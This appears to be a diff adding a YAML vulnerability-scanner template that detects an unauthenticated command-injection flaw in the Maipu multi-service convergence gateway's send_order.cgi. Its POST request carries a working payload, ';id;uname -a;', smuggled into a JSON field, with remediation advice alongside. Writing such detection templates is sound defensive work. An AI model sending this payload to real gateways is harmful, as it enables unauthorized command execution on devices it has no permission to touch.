@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0413
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /send_order.cgi?parameter=operation
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: '{"opid":"1","name":";id;uname -a;","type":"rest"}'
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 迈普多业务融合网关send_order.cgi存在命令执行漏洞
+    Description: |-
+      迈普多业务融合网关是迈普通信技术股份有限公司自主研发的多业务无线融合网关，拥有融合网关功能、精准流控、上网行为管理、智能选路…等强大功能，并支持对接迈普云平台，实现远程运维和集中管理，很好的满足了医疗/教育等场景要求的全面一体化的网络需求。迈普多业务融合网关send_order.cgi存在命令执行漏洞，未经身份验证的远程攻击者可利用此漏洞执行任意系统指令，从而获取服务器权限。
+      载荷里执行的是 `id` 命令输出（uid=/gid=），响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：title=="迈普多业务融合网关"
+  en:
+    Name: Maipu Multi-Service Convergence Gateway send_order.cgi Command Execution Vulnerability
+    Description: |-
+      The Maipu multi-service convergence gateway is a multi-service wireless convergence gateway independently developed by Maipu Communication Technology Co., Ltd. It offers powerful features such as convergence gateway functions, precise traffic control, Internet behavior management, and intelligent route selection…, and supports integration with the Maipu cloud platform for remote O&M and centralized management, well meeting the comprehensive, integrated network requirements of scenarios such as healthcare and education. A command execution vulnerability exists in the Maipu multi-service convergence gateway's send_order.cgi; an unauthenticated remote attacker can exploit this vulnerability to execute arbitrary system commands and thereby obtain server privileges.
+      The payload executes the `id` command (uid=/gid= output); a match is declared when the response body shows its output signature — echoed command execution output is hard evidence.
+      The echo signature is short; false positives are possible if the page itself contains the same text (manually verify the matched evidence). If the target disables the command or there is no echo, use an out-of-band (OOB) template instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke commands in argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: title=="迈普多业务融合网关"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
